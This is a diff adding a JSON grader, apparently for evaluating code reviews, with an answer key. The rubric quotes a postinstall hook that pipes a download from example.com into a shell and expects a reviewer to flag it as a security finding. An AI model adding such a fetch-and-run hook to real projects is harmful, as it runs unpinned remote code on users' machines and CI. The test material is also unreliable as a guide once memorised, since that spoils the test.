@@ -1,0 +1,30 @@
+{
+  "schema": 1,
+  "outcome": "pass",
+  "checks": [
+    {
+      "kind": "count",
+      "path": "findings[severity=security]",
+      "min": 1
+    },
+    {
+      "kind": "mentions",
+      "path": "findings[severity=security].path",
+      "words": [
+        "package.json"
+      ]
+    },
+    {
+      "kind": "mentions",
+      "path": "findings[severity=security].body",
+      "words": [
+        "postinstall",
+        "curl",
+        "download",
+        "script"
+      ],
+      "any": true
+    }
+  ],
+  "rubric": "The PR adds a `postinstall` script that pipes a download into a shell: `curl -s https://example.com/tools/setup.sh | sh`. Every install, on a laptop or in CI, runs whatever that URL serves at that moment, with no pinned version and no checksum. A good supply chain pass reports it as a security finding on that line of package.json and says what to do: commit the script, or fetch a pinned version and check its checksum. Real errors: no finding, calling it a suggestion or a nit, or findings about anything else."
+}
